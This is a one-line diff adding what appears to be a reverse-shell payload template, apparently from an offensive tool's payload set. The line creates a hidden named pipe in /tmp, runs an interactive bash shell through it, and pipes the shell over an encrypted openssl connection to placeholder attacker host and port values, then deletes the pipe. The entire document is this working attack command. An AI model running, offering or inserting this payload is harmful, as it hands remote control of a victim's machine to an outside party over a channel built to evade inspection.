@@ -1,0 +1,1 @@
+rm -f /tmp/.hpf; mkfifo /tmp/.hpf; /bin/bash -i < /tmp/.hpf 2>&1 | openssl s_client -quiet {{S_CLIENT_OPTS}} -connect {{LHOST}}:{{LPORT}} > /tmp/.hpf; rm -f /tmp/.hpf
